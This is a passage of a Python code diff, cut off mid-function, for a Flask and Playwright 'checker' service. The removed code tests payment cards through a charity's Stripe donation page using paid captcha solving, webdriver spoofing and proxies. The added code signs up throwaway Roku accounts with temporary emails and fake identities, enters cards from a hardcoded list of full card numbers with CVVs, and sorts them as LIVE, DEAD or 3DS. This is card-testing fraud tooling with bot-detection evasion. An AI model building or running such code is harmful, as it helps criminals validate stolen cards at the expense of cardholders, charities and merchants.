@@ -1,672 +1,1112 @@
-from flask import Flask, request, jsonify
-from flask_cors import CORS
 import os
 import re
-import threading
 import time
-import asyncio
-import random
-import logging
 import base64
-import datetime
-from datetime import datetime as dt
-from playwright.async_api import async_playwright, TimeoutError as PlaywrightTimeoutError
+import logging
+import threading
+import random
 import requests
+from datetime import datetime
+from flask import Flask, request, jsonify
+from flask_cors import CORS
+from playwright.sync_api import sync_playwright, TimeoutError as PlaywrightTimeout
 
-# Configuración de logging
-logging.basicConfig(level=logging.INFO)
+# ========== CONFIGURACIÓN ==========
+HEADLESS = os.environ.get('HEADLESS', 'false').lower() == 'true'
+ROKU_SIGNUP_URL = os.environ.get(
+    'ROKU_SIGNUP_URL',
+    'https://my.roku.com/signup?next=https%3A%2F%2Fwww.roku.com%2F'
+)
+ROKU_PAYMENT_URL = 'https://my.roku.com/payment/account'
+CAPTCHA_WAIT = int(os.environ.get('CAPTCHA_WAIT', '180'))
+MAX_RETRIES_PER_CARD = int(os.environ.get('MAX_RETRIES_PER_CARD', '3'))
+MAX_SIGNUP_RETRIES = int(os.environ.get('MAX_SIGNUP_RETRIES', '5'))
+
+FIXED_NAME = "aa"
+FIXED_LASTNAME = "aa"
+FIXED_PASSWORD = "aaaaaaaa"
+FIXED_BIRTH_MONTH_VALUE = '1'
+FIXED_BIRTH_DAY_VALUE = '15'
+FIXED_BIRTH_YEAR_VALUE = '1990'
+FIXED_GENDER_VALUES = ['Male', 'M', 'm', 'male', 'Masculino', '1']
+
+BILLING_ADDRESS = "Av. Reforma 123"
+BILLING_CITY = "Ciudad de México"
+BILLING_REGION = "CDMX"
+BILLING_POSTAL = "06000"
+BILLING_PHONE = "55" + "".join(random.choices("0123456789", k=8))
+FIXED_CVV = "0000"
+
+# Solo para /api/create-single y /api/create-batch (modo hardcoded)
+CARD_INPUTS = [
+    "5256784430016294|03|2030|538",
+    "5256784430057793|03|2030|712",
+    "5256784430073196|03|2030|465",
+    "5256784430030097|03|2030|245",
+    "5256784430038298|03|2030|445",
+    "5256784430072495|03|2030|539",
+    "5256784430021690|03|2030|237",
+    "5256784430017490|03|2030|678",
+    "5256784430038991|03|2030|952",
+    "5256784430012590|03|2030|261",
+    "5256784430089390|03|2030|425",
+    "5256784430096494|03|2030|953",
+    "5256784430097591|03|2030|348",
+    "5256784430019595|03|2030|237",
+    "5256784430003995|03|2030|258"
+]
+
+logging.basicConfig(level=logging.INFO, format='%(asctime)s - %(levelname)s - %(message)s')
 logger = logging.getLogger(__name__)
 
 app = Flask(__name__)
 CORS(app)
 
-# ==================== CONFIGURACIÓN ====================
-HEADLESS = os.environ.get('HEADLESS', 'true').lower() == 'true'
-API_KEY_2CAPTCHA = os.environ.get('API_KEY_2CAPTCHA', '')
-API_KEY_ANTICAPTCHA = os.environ.get('API_KEY_ANTICAPTCHA', '')
-API_KEY_CAPSOLVER = os.environ.get('API_KEY_CAPSOLVER', '')
-EDUPAM_DONOR_NAME = os.environ.get('EDUPAM_DONOR_NAME', '')
-EDUPAM_DONOR_LASTNAME = os.environ.get('EDUPAM_DONOR_LASTNAME', '')
-EDUPAM_DONOR_EMAIL = os.environ.get('EDUPAM_DONOR_EMAIL', '')
-EDUPAM_BASE_URL = os.environ.get('EDUPAM_BASE_URL', 'https://www.edupam.org')
-EDUPAM_ENDPOINT = os.environ.get('EDUPAM_ENDPOINT', '/mx/dona/')
-DONATION_AMOUNT = int(os.environ.get('DONATION_AMOUNT', '50'))
-MAX_WORKERS = int(os.environ.get('MAX_WORKERS', '2'))
-
-USE_PROXY = False
-PROXY_STRING = os.environ.get('PROXY_STRING', '')
-PROXY_SERVER = os.environ.get('PROXY_SERVER', '')
-PROXY_USERNAME = os.environ.get('PROXY_USERNAME', '')
-PROXY_PASSWORD = os.environ.get('PROXY_PASSWORD', '')
-
-def parse_proxy_string(proxy_string):
-    if not proxy_string:
-        return None
-    try:
-        auth, host = proxy_string.split('@', 1)
-        username, password = auth.split(':', 1)
-        if not host.startswith(('http://', 'https://')):
-            host = 'http://' + host
-        return {'server': host, 'username': username, 'password': password}
-    except Exception as e:
-        logger.error(f"Error parseando PROXY_STRING: {e}")
-        return None
-
-proxy_config = None
-if USE_PROXY:
-    if PROXY_STRING:
-        proxy_config = parse_proxy_string(PROXY_STRING)
-        if proxy_config:
-            logger.info(f"✅ Proxy configurado: {proxy_config['server']}")
-    if not proxy_config and PROXY_SERVER:
-        proxy_config = {'server': PROXY_SERVER, 'username': PROXY_USERNAME, 'password': PROXY_PASSWORD}
-        logger.info(f"✅ Proxy configurado vía individuales: {PROXY_SERVER}")
-else:
-    logger.info("ℹ️ Proxy desactivado")
-
 checking_status = {
-    'active': False,
-    'processed': 0,
-    'live': 0,
-    'decline': 0,
-    'threeds': 0,
-    'error': 0,
-    'current': '',
-    'results': [],
-    'stop_on_live': False
+    'active': False, 'processed': 0, 'success': 0, 'error': 0,
+    'current': '', 'results': [], 'thread': None, 'stop_on_success': False
 }
 
-def get_random_user_agent():
-    agents = [
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/121.0.0.0 Safari/537.36",
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:122.0) Gecko/20100101 Firefox/122.0",
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Edge/120.0.0.0"
-    ]
-    return random.choice(agents)
 
-def get_random_name():
-    names = ["Juan","Jose","Luis","Carlos","Miguel","Maria","Ana","Laura","Carmen","Sofia"]
-    lastnames = ["Garcia","Martinez","Lopez","Gonzalez","Rodriguez","Fernandez","Perez","Sanchez","Ramirez","Torres"]
-    return random.choice(names), random.choice(lastnames)
+# =====================================================================
+# CORREO TEMPORAL — Guerrilla Mail
+# =====================================================================
+class TempEmailGuerrilla:
+    BASE = "https://api.guerrillamail.com/ajax.php"
 
-def get_random_birthdate():
-    start = dt(1964, 1, 1)
-    end = dt(2004, 12, 31)
-    delta = (end - start).days
-    rand_days = random.randint(0, delta)
-    return (start + datetime.timedelta(days=rand_days)).strftime("%Y-%m-%d")
+    def __init__(self):
+        self.session = requests.Session()
+        self.session.headers.update({
+            'User-Agent': 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 '
+                          '(KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36',
+            'Accept': 'application/json',
+        })
+        self.email = None
+        self.sid_token = None
 
-STEALTH_JS = """
-    Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
-    Object.defineProperty(navigator, 'languages', { get: () => ['es-ES', 'es', 'en-US', 'en'] });
-    Object.defineProperty(navigator, 'plugins', { get: () => [1, 2, 3, 4, 5] });
-"""
-
-async def solve_captcha_api_async(page_url, sitekey):
-    if not API_KEY_2CAPTCHA:
-        logger.warning("No API key for 2Captcha")
-        return None
-    
-    def _solve():
+    def create(self):
         try:
-            data = {
-                "clientKey": API_KEY_2CAPTCHA,
-                "task": {
-                    "type": "HCaptchaTaskProxyless",
-                    "websiteURL": page_url,
-                    "websiteKey": sitekey,
-                    "isInvisible": False
-                }
-            }
-            resp = requests.post("https://api.2captcha.com/createTask", json=data, timeout=60)
-            result = resp.json()
-            if result.get("errorId", 1) != 0:
-                logger.error(f"2Captcha error: {result.get('errorDescription')}")
-                return None
-            task_id = result["taskId"]
-            logger.info(f"2Captcha task created: {task_id}")
-            
-            for _ in range(60):
-                time.sleep(5)
-                resp2 = requests.post("https://api.2captcha.com/getTaskResult", 
-                                      json={"clientKey": API_KEY_2CAPTCHA, "taskId": task_id}, timeout=60)
-                status = resp2.json()
-                if status.get("status") == "ready":
-                    token = status.get("solution", {}).get("gRecaptchaResponse")
-                    if token:
-                        logger.info("✅ hCaptcha resuelto")
-                        return token
-                elif status.get("status") == "processing":
-                    continue
-                else:
-                    logger.error(f"2Captcha error: {status}")
-                    return None
-            return None
+            r = self.session.get(self.BASE, params={
+                "f": "get_email_address", "ip": "127.0.0.1", "agent": "Mozilla/5.0"
+            }, timeout=15)
+            data = r.json()
+            self.email = data.get("email_addr")
+            self.sid_token = data.get("sid_token")
+            if self.email and self.sid_token:
+                logger.info(f"📧 Correo temporal: {self.email}")
+                return self.email
         except Exception as e:
-            logger.error(f"2Captcha exception: {e}")
-            return None
-    
-    loop = asyncio.get_running_loop()
-    return await loop.run_in_executor(None, _solve)
+            logger.error(f"Error creando correo: {e}")
+        return None
 
-async def solve_captcha_if_present(page):
-    try:
-        sitekey = None
-        for frame in page.frames:
-            url = frame.url.lower()
-            if "hcaptcha.com" in url and "js.stripe.com" not in url:
-                match = re.search(r'sitekey=([^&]+)', frame.url)
-                if match:
-                    sitekey = match.group(1)
-                    logger.info(f"🧩 hCaptcha detectado (frame): {sitekey[:10]}...")
-                    break
-        if not sitekey:
-            elem = await page.query_selector('[data-sitekey]')
-            if elem:
-                sitekey = await elem.get_attribute('data-sitekey')
-                logger.info(f"🧩 hCaptcha detectado (DOM): {sitekey[:10]}...")
-        
-        if sitekey:
-            token = await solve_captcha_api_async(page.url, sitekey)
-            if token and len(token) > 20:
-                await page.evaluate(f"""
-                    (token) => {{
-                        let h = document.getElementsByName('h-captcha-response');
-                        if(h.length) h[0].value = token;
-                        let g = document.getElementById('g-recaptcha-response');
-                        if(g) g.value = token;
-                        if(typeof hcaptcha !== 'undefined') {{
-                            try {{ hcaptcha.setData(token); }} catch(e) {{}}
-                        }}
-                        document.querySelector('[name="h-captcha-response"]')?.dispatchEvent(new Event('input', {{ bubbles: true }}));
-                    }}
-                """, token)
-                logger.info("✅ Token inyectado")
-                await asyncio.sleep(3)
-                return True
-            else:
-                logger.warning("❌ Fallo al resolver captcha")
-                return False
-        return True
-    except Exception as e:
-        logger.error(f"Error en solve_captcha: {e}")
+
+# =====================================================================
+# CHECKER ROKU
+# =====================================================================
+class RokuSignupChecker:
+    SLOW_MO_MS = 500
+    PAUSE = 1.5
+    PAYMENT_PAUSE = 2.5
+    SELECT_TIMEOUT = 2000
+
+    def __init__(self, headless=False):
+        self.headless = headless
+        self.url = ROKU_SIGNUP_URL
+
+    def _stealth_js(self):
+        return """
+            Object.defineProperty(navigator, 'webdriver', { get: () => undefined });
+            Object.defineProperty(navigator, 'languages', { get: () => ['es-MX','es','en-US','en'] });
+        """
+
+    def _random_user_agent(self):
+        return random.choice([
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+            "(KHTML, like Gecko) Chrome/122.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0",
+        ])
+
+    def _cleanup(self, page, context, browser, playwright):
+        try:
+            if page: page.close()
+        except: pass
+        try:
+            if context: context.close()
+        except: pass
+        try:
+            if browser: browser.close()
+        except: pass
+        try:
+            if playwright: playwright.stop()
+        except: pass
+
+    def _human_settle(self, page, seconds=10):
+        logger.info(f"⏸️ Settle humano de {seconds}s...")
+        try:
+            vp = page.viewport_size or {'width': 1366, 'height': 768}
+            page.mouse.move(
+                random.randint(150, vp['width'] - 150),
+                random.randint(150, vp['height'] - 150),
+                steps=random.randint(10, 20)
+            )
+            time.sleep(0.8)
+            page.mouse.wheel(0, random.randint(150, 350))
+            time.sleep(1.0)
+            page.mouse.move(
+                random.randint(150, vp['width'] - 150),
+                random.randint(150, vp['height'] - 150),
+                steps=random.randint(8, 15)
+            )
+            time.sleep(0.8)
+            page.mouse.wheel(0, -random.randint(50, 150))
+            time.sleep(0.8)
+            remaining = max(0, seconds - 4.2)
+            if remaining > 0:
+                time.sleep(remaining)
+        except Exception as e:
+            logger.debug(f"Settle: {e}")
+            time.sleep(seconds)
+
+    def _try_fill(self, page, candidates, value, field_name):
+        for sel in candidates:
+            try:
+                loc = page.locator(sel).first
+                if loc.count() == 0:
+                    continue
+                loc.scroll_into_view_if_needed(timeout=2000)
+                if not loc.is_visible() or not loc.is_editable():
+                    continue
+                try:
+                    loc.evaluate("el => el.style.outline = '3px solid red'")
+                except: pass
+                loc.click()
+                time.sleep(0.3)
+                loc.fill("")
+                time.sleep(0.2)
+                loc.type(value, delay=80)
+                time.sleep(0.3)
+                if loc.input_value() == value:
+                    logger.info(f"   ✅ {field_name} = '{value}'")
+                    return True
+            except Exception as e:
+                logger.debug(f"   ✗ {field_name} con {sel}: {e}")
+        logger.error(f"   ❌ NO se pudo rellenar {field_name}")
         return False
 
-class EduSession:
-    def __init__(self):
-        self.playwright = None
-        self.browser = None
-        self.context = None
-        self.page = None
-        self.is_open = False
-        self.proxy = None
-        if USE_PROXY and proxy_config:
-            self.proxy = {
-                "server": proxy_config['server'],
-                "username": proxy_config['username'],
-                "password": proxy_config['password']
-            }
+    def _fill_mui_input(self, page, selector_candidates, value, field_name):
+        value_digits = re.sub(r'\D', '', value)
+        is_numeric = len(value_digits) >= 6
 
-    async def start_browser(self):
-        await self.close()
+        for sel in selector_candidates:
+            try:
+                loc = page.locator(sel).first
+                if loc.count() == 0:
+                    continue
+                loc.scroll_into_view_if_needed(timeout=2000)
+                if not loc.is_visible():
+                    continue
+                try:
+                    loc.evaluate("el => el.style.outline = '3px solid lime'")
+                except: pass
+                loc.click()
+                time.sleep(0.2)
+                loc.fill("", timeout=3000)
+                time.sleep(0.15)
+                loc.fill(value, timeout=3000)
+                time.sleep(0.5)
+
+                current = loc.input_value()
+                current_digits = re.sub(r'\D', '', current)
+                match = (current_digits == value_digits) if is_numeric else (current == value)
+                if match:
+                    logger.info(f"      ✅ {field_name} = '{current}'")
+                    return True
+
+                loc.fill("", timeout=3000)
+                time.sleep(0.1)
+                loc.type(value, delay=40)
+                time.sleep(0.5)
+                current = loc.input_value()
+                current_digits = re.sub(r'\D', '', current)
+                match = (current_digits == value_digits) if is_numeric else (current == value)
+                if match:
+                    logger.info(f"      ✅ {field_name} = '{current}' (type)")
+                    return True
+            except Exception as e:
+                logger.debug(f"      ✗ {field_name} con {sel}: {e}")
+        logger.error(f"      ❌ NO se pudo rellenar {field_name}")
+        return False
+
+    def _replace_card_number(self, page, card_number):
+        expected_digits = re.sub(r'\D', '', card_number)
+        for sel in [
+            'input#roku-pay-card-form-number',
+            'input[data-cy="roku-pay-card-form-number-input"]',
+            'input[name="cc_number"]',
+            'input[autocomplete="cc-number"]',
+        ]:
+            try:
+                loc = page.locator(sel).first
+                if loc.count() == 0 or not loc.is_visible():
+                    continue
+                loc.dblclick()
+                time.sleep(0.4)
+                page.keyboard.press("Backspace")
+                time.sleep(0.3)
+                if loc.input_value():
+                    loc.fill("")
+                    time.sleep(0.2)
+                loc.type(card_number, delay=50)
+                time.sleep(0.5)
+                current_digits = re.sub(r'\D', '', loc.input_value())
+                if current_digits == expected_digits:
+                    logger.info(f"      ✅ Número reemplazado = '{loc.input_value()}'")
+                    return True
+            except Exception as e:
+                logger.debug(f"      ✗ replace número: {e}")
+        return False
+
+    def _fill_card_number_smart(self, page, card_number):
+        for sel in [
+            'input#roku-pay-card-form-number',
+            'input[data-cy="roku-pay-card-form-number-input"]',
+            'input[name="cc_number"]',
+            'input[autocomplete="cc-number"]',
+        ]:
+            try:
+                loc = page.locator(sel).first
+                if loc.count() == 0 or not loc.is_visible():
+                    continue
+                current = loc.input_value() or ""
+                current_digits = re.sub(r'\D', '', current)
+                if len(current_digits) >= 13:
+                    return self._replace_card_number(page, card_number)
+                else:
+                    return self._fill_mui_input(page, [sel], card_number, "Número tarjeta")
+            except:
+                continue
+        return False
+
+    def _ensure_address_filled(self, page):
+        logger.info("   📝 Verificando dirección...")
+        fields = [
+            (['input#roku-pay-billing-address-line1',
+              'input[data-cy="roku-pay-billing-address-line1-input"]',
+              'input[name="line1"]'], BILLING_ADDRESS, "Dirección", True),
+            (['input#roku-pay-billing-address-city',
+              'input[data-cy="roku-pay-billing-address-city-input"]',
+              'input[name="city"]'], BILLING_CITY, "Ciudad", False),
+            (['input#roku-pay-billing-address-state',
+              'input[data-cy="roku-pay-billing-address-state-input"]',
+              'input[name="state"]'], BILLING_REGION, "Región", False),
+            (['input#roku-pay-billing-address-postalCode',
+              'input[data-cy="roku-pay-billing-address-postalCode-input"]',
+              'input[name="postal_code"]'], BILLING_POSTAL, "Código Postal", False),
+            (['input#roku-pay-billing-address-phone',
+              'input[data-cy="roku-pay-billing-address-phone-input"]',
+              'input[name="telephone"]'], BILLING_PHONE, "Teléfono", False),
+        ]
+        for selectors, value, name, is_address in fields:
+            filled = False
+            for sel in selectors:
+                try:
+                    loc = page.locator(sel).first
+                    if loc.count() > 0 and loc.is_visible():
+                        current = loc.input_value()
+                        if current and current.strip():
+                            filled = True
+                            break
+                except: continue
+            if not filled:
+                self._fill_mui_input(page, selectors, value, name)
+                if is_address:
+                    try:
+                        page.keyboard.press("Escape")
+                        time.sleep(0.3)
+                    except: pass
+                time.sleep(0.3)
+
+    def _close_modal_x(self, page):
         try:
-            self.playwright = await async_playwright().start()
-            logger.info("🚀 Iniciando navegador (EduSession ASYNC)...")
-            
-            if self.proxy:
-                proxy_server = self.proxy.get('server')
-                if proxy_server and not proxy_server.startswith(('http://', 'https://')):
-                    self.proxy['server'] = 'http://' + proxy_server
-            
-            launch_options = {
-                "headless": HEADLESS,
-                "slow_mo": 100,
-                "firefox_user_prefs": {
-                    "network.cookie.cookieBehavior": 0,
-                    "privacy.trackingprotection.enabled": False,
-                    "dom.security.https_only_mode": False
-                }
-            }
-            if self.proxy:
-                launch_options["proxy"] = self.proxy
-            
-            self.browser = await self.playwright.firefox.launch(**launch_options)
-            self.context = await self.browser.new_context(
-                user_agent=get_random_user_agent(),
-                viewport={'width': 1280, 'height': 720},
-                locale="es-MX",
-                timezone_id="America/Mexico_City"
-            )
-            # 🔥 TIMEOUT GLOBAL DE 600 SEGUNDOS
-            self.context.set_default_timeout(600000)
-            
-            await self.context.add_init_script(STEALTH_JS)
-            self.page = await self.context.new_page()
-            self.is_open = True
-            url = f"{EDUPAM_BASE_URL}{EDUPAM_ENDPOINT}"
-            logger.info(f"Navegando a {url}...")
-            await self.page.goto(url, timeout=600000, wait_until="domcontentloaded")
+            btn = page.locator('button:has(svg path[d*="M4.565 4.146"])').first
+            if btn.count() > 0 and btn.is_visible():
+                btn.click()
+                time.sleep(2)
+                return True
+        except: pass
+        for sel in ['button[aria-label*="close" i]', 'button[aria-label*="cerrar" i]']:
+            try:
+                btn = page.locator(sel).first
+                if btn.count() > 0 and btn.is_visible():
+                    btn.click()
+                    time.sleep(2)
+                    return True
+            except: continue
+        try:
+            page.keyboard.press("Escape")
+            time.sleep(1.5)
             return True
-        except Exception as e:
-            logger.error(f"Error start_browser: {e}")
-            await self.close()
+        except: pass
+        return False
+
+    def _modal_is_open(self, page):
+        try:
+            loc = page.locator('input#roku-pay-card-form-number').first
+            return loc.count() > 0 and loc.is_visible()
+        except:
             return False
 
-    async def close(self):
-        if self.page:
-            try: await self.page.close()
-            except: pass
-        if self.context:
-            try: await self.context.close()
-            except: pass
-        if self.browser:
-            try: await self.browser.close()
-            except: pass
-        if self.playwright:
-            try: await self.playwright.stop()
-            except: pass
-        self.page = None
-        self.context = None
-        self.browser = None
-        self.playwright = None
-        self.is_open = False
+    def _open_card_panel_normal(self, page):
+        try:
+            option = page.locator('p:has-text("Tarjeta de crédito o débito")').first
+            if option.count() > 0 and option.is_visible():
+                option.click()
+                logger.info("   ✅ Panel abierto")
+                return True
+        except: pass
+        try:
+            page.locator('text=Tarjeta de crédito').first.click(timeout=3000)
+            logger.info("   ✅ Panel abierto (fallback)")
+            return True
+        except: pass
+        return False
 
-    async def process_card(self, card_string, amount=None):
-        if not self.is_open or not self.page:
-            if not await self.start_browser():
-                return {"status": "ERROR", "message": "Browser init failed", "card": "****"}
-        
-        page = self.page
-        stripe_data = {"status": None, "body": None}
-        
-        async def handle_response(response):
-            if "api.stripe.com" in response.url and "confirm" in response.url:
+    def _click_replace_payment_method(self, page):
+        time.sleep(2)
+        replace_clicked = False
+        try:
+            link = page.locator('[data-cy="roku-pay-mop-card-replace-link"]').first
+            if link.count() > 0 and link.is_visible():
+                link.click()
+                replace_clicked = True
+        except: pass
+        if not replace_clicked:
+            try:
+                link = page.get_by_text('Reemplazar el método de pago').first
+                if link.count() > 0 and link.is_visible():
+                    link.click()
+                    replace_clicked = True
+            except: pass
+        if not replace_clicked:
+            return self._open_card_panel_normal(page)
+        time.sleep(2.5)
+        return self._open_card_panel_normal(page)
+
+    def _reload_and_reopen_panel(self, page, has_live):
+        try:
+            page.goto(ROKU_PAYMENT_URL, wait_until='networkidle', timeout=60000)
+        except PlaywrightTimeout:
+            pass
+        time.sleep(self.PAYMENT_PAUSE * 2)
+        if self._modal_is_open(page):
+            self._close_modal_x(page)
+            time.sleep(2)
+        if has_live:
+            return self._click_replace_payment_method(page)
+        else:
+            return self._open_card_panel_normal(page)
+
+    # 🔥 DETECCIÓN CON 3DS
+    def _detect_payment_result(self, page, card_last4, timeout=25):
+        logger.info(f"   ⏳ Esperando resultado para ****{card_last4} (máx {timeout}s)...")
+        time.sleep(3)
+
+        start = time.time()
+        while time.time() - start < timeout:
+            try:
+                # 🛡️ 3DS: popup nuevo
                 try:
-                    if "application/json" in response.headers.get("content-type", ""):
-                        stripe_data["body"] = await response.json()
-                    else:
-                        stripe_data["body"] = await response.text()
-                except:
-                    pass
-        
-        page.on("response", handle_response)
-        
+                    if len(page.context.pages) > 1:
+                        logger.info(f"   🛡️ Popup detectado → 3DS")
+                        return '3DS'
+                except: pass
+
+                # 🛡️ 3DS: iframe de challenge
+                try:
+                    for frame in page.frames:
+                        fu = frame.url.lower()
+                        if any(k in fu for k in ['challenge', '3dsecure', 'cardinal', 'centinel', 'acs.']):
+                            logger.info(f"   🛡️ 3DS detectado (frame): {fu[:80]}")
+                            return '3DS'
+                except: pass
+
+                content_lower = page.content().lower()
+                content_raw = page.content()
+
+                # 🛡️ 3DS: texto
+                if any(k in content_lower for k in [
+                    '3d secure', 'authentication required', 'verify your identity',
+                    'verificación de seguridad', 'challenge required', 'autenticación de tarjeta'
+                ]):
+                    logger.info(f"   🛡️ 3DS detectado (texto)")
+                    return '3DS'
+
+                # ERROR TEMP
+                if 'se produjo un error' in content_lower:
+                    logger.warning(f"   ⚠️ 'Se produjo un error' para ****{card_last4} → reintentando")
+                    return 'ERROR_TEMP'
+
+                # DEAD
+                if 'no se puede validar' in content_lower or 'comprueba los datos' in content_lower:
+                    logger.info(f"   ❌ DEAD detectado para ****{card_last4}")
+                    return 'DEAD'
+
+                # LIVE: modal verde
+                if ('se guardó tu método de pago' in content_lower or
+                        'se guardo tu metodo de pago' in content_lower):
+                    logger.info(f"   ✅ Modal verde → LIVE ****{card_last4}")
+                    time.sleep(1.5)
+                    content_check = page.content().lower()
+                    if 'se produjo un error' in content_check:
+                        return 'ERROR_TEMP'
+                    if 'no se puede validar' in content_check:
+                        return 'DEAD'
+                    return 'LIVE'
+
+                # LIVE: tarjeta listada
+                card_pattern = rf'[•●○▪▫◾◽*]{{2,}}\s*{re.escape(card_last4)}\b'
+                if re.search(card_pattern, content_raw):
+                    logger.info(f"   ✅ Tarjeta ****{card_last4} listada → LIVE")
+                    time.sleep(1.5)
+                    content_check = page.content().lower()
+                    if 'se produjo un error' in content_check:
+                        return 'ERROR_TEMP'
+                    if 'no se puede validar' in content_check:
+                        return 'DEAD'
+                    return 'LIVE'
+
+            except Exception as e:
+                logger.debug(f"      ✗ detect: {e}")
+            time.sleep(1)
+
+        logger.warning(f"   ⚠️ UNKNOWN para ****{card_last4}")
+        return 'UNKNOWN'
+
+    def _click_save_button(self, page):
+        for btn_sel in [
+            'button[data-cy*="submit" i]',
+            'button[data-cy*="save" i]',
+            'button[type="submit"]',
+        ]:
+            try:
+                btn = page.locator(btn_sel).first
+                if btn.count() > 0 and btn.is_visible():
+                    btn.click()
+                    return True
+            except: continue
+        for btn_text in ['Guardar', 'Continuar', 'Save', 'Agregar', 'Añadir', 'Submit']:
+            try:
+                btn = page.get_by_role("button", name=re.compile(btn_text, re.IGNORECASE))
+                if btn.count() > 0 and btn.first.is_visible():
+                    btn.first.click()
+                    return True
+            except: continue
+        return False
+
+    def _select_option_safe(self, select_loc, preferred_values, preferred_labels, field_name):
+        if select_loc.count() == 0:
+            return False
+        try:
+            options = select_loc.evaluate(
+                "el => Array.from(el.options).map(o => ({v: o.value, t: o.text}))"
+            )
+        except:
+            options = []
+        for v in preferred_values:
+            try:
+                select_loc.select_option(value=v, timeout=self.SELECT_TIMEOUT)
+                logger.info(f"   ✅ {field_name} = '{v}'")
+                return True
+            except: pass
+        for lbl in preferred_labels:
+            try:
+                select_loc.select_option(label=lbl, timeout=self.SELECT_TIMEOUT)
+                logger.info(f"   ✅ {field_name} = '{lbl}'")
+                return True
+            except: pass
+        for i, opt in enumerate(options):
+            v = opt.get('v', '')
+            if v and v not in ('', 'default', '-1'):
+                try:
+                    select_loc.select_option(index=i, timeout=self.SELECT_TIMEOUT)
+                    return True
+                except: continue
+        return False
+
+    def _detect_captcha_real(self, page):
+        captcha_keywords = [
+            'verifica que eres humano', 'verificar que eres humano',
+            'verify you are human', 'soy humano', "i'm human",
+            'i am human', 'no soy un robot', 'presiona y mantén',
+            'press and hold', 'completa el captcha',
+            'complete the captcha', 'resuelve el captcha',
+        ]
+        for kw in captcha_keywords:
+            try:
+                loc = page.get_by_text(re.compile(kw, re.IGNORECASE))
+                count = loc.count()
+                for i in range(count):
+                    try:
+                        if loc.nth(i).is_visible(timeout=300):
+                            logger.warning(f"🚨 Captcha REAL: '{kw}'")
+                            return True
+                    except: continue
+            except: pass
+        return False
+
+    def _fill_registration(self, page, email):
+        page.wait_for_selector('input', timeout=30000)
+        time.sleep(self.PAUSE * 2)
+
+        self._try_fill(page, ['input[type="email"]', 'input#email'], email, "EMAIL")
+        time.sleep(self.PAUSE)
+        self._try_fill(page, ['input#firstname'], FIXED_NAME, "NOMBRE")
+        time.sleep(self.PAUSE * 0.5)
+        self._try_fill(page, ['input#lastname'], FIXED_LASTNAME, "APELLIDO")
+        time.sleep(self.PAUSE * 0.5)
+        self._try_fill(page, ['input#password'], FIXED_PASSWORD, "PASSWORD")
+        time.sleep(self.PAUSE * 0.5)
+
+        self._select_option_safe(page.locator('select#birthMonth').first,
+                                 [FIXED_BIRTH_MONTH_VALUE, '01'], ['Enero'], 'birthMonth')
+        time.sleep(0.3)
+        self._select_option_safe(page.locator('select#birthDay').first,
+                                 [FIXED_BIRTH_DAY_VALUE, '15'], ['15'], 'birthDay')
+        time.sleep(0.3)
+        self._select_option_safe(page.locator('select#birthYear').first,
+                                 [FIXED_BIRTH_YEAR_VALUE, '1990'], ['1990'], 'birthYear')
+        time.sleep(self.PAUSE * 0.5)
+
+        self._select_option_safe(page.locator('select#gender').first,
+                                 FIXED_GENDER_VALUES, ['Masculino', 'Male', 'M'], 'gender')
+        time.sleep(self.PAUSE * 0.5)
+
+        for cb_id in ['ageAgreement', 'termsAndConditionsAgreement',
+                      'latamPrivacyAgreement', 'newsLetterAgreement']:
+            loc = page.locator(f'input#{cb_id}').first
+            if loc.count() > 0:
+                try:
+                    loc.check(force=True, timeout=3000)
+                except: pass
+                time.sleep(0.3)
+        time.sleep(self.PAUSE)
+
+    # 🔥 NUEVO: FLUJO PARA /api/check-card (una sola tarjeta desde el frontend)
+    def check_single_card(self, card_string, amount_str):
         parts = card_string.strip().split('|')
         if len(parts) < 4:
-            return {"status": "ERROR", "message": "Formato inválido", "card": card_string[:4]+"****"}
-        cc_num, mm, yy, cvv = parts[0], parts[1], parts[2], parts[3]
-        if len(yy) == 2:
-            yy = "20" + yy
-        card_last4 = cc_num[-4:]
-        
+            return {'success': False, 'status': 'ERROR', 'message': 'Formato inválido',
+                    'original_status': '⚠️ Error', 'response': {}}
+
+        card_last4 = parts[0][-4:] if len(parts[0]) >= 4 else '????'
         try:
-            current_url = page.url.rstrip('/')
-            target_url = f"{EDUPAM_BASE_URL}{EDUPAM_ENDPOINT}".rstrip('/')
-            if current_url != target_url:
-                await page.goto(target_url, timeout=600000)
-            else:
-                # 🔥 AÑADIR TIMEOUT A reload()
-                await page.reload(timeout=600000)
-            
-            # 🔥 TIMEOUT EXPLÍCITO
-            await page.wait_for_selector('input[name="name"]', timeout=600000)
-            
-            if EDUPAM_DONOR_NAME and EDUPAM_DONOR_LASTNAME:
-                name = EDUPAM_DONOR_NAME
-                lastname = EDUPAM_DONOR_LASTNAME
-            else:
-                name, lastname = get_random_name()
-            
-            if EDUPAM_DONOR_EMAIL:
-                email = EDUPAM_DONOR_EMAIL
-            else:
-                email = f"{name.lower()}.{lastname.lower()}{random.randint(10,999)}@gmail.com"
-            
-            birthdate = get_random_birthdate()
-            donation_amount = amount if amount else DONATION_AMOUNT
-            
-            await page.fill('input[name="name"]', name)
-            await page.fill('input[name="lastname"]', lastname)
-            await page.fill('input[name="email"]', email)
-            await page.fill('input[name="birthdate"]', birthdate)
-            await page.fill('input[name="quantity"]', str(donation_amount))
-            
-            if await page.is_visible('#dr-type'):
-                await page.click('#dr-type', timeout=600000)
-            elif await page.is_visible('input#r-type'):
-                await page.check('input#r-type', force=True, timeout=600000)
-            
-            stripe_frame = page.frame_locator("iframe[name^='__privateStripeFrame']").first
-            if not stripe_frame:
-                stripe_frame = page.frame_locator("#card-element iframe")
-            
-            await stripe_frame.locator('input[name="cardnumber"]').fill(cc_num)
-            await stripe_frame.locator('input[name="exp-date"]').fill(mm + yy[-2:])
-            await stripe_frame.locator('input[name="cvc"]').fill(cvv)
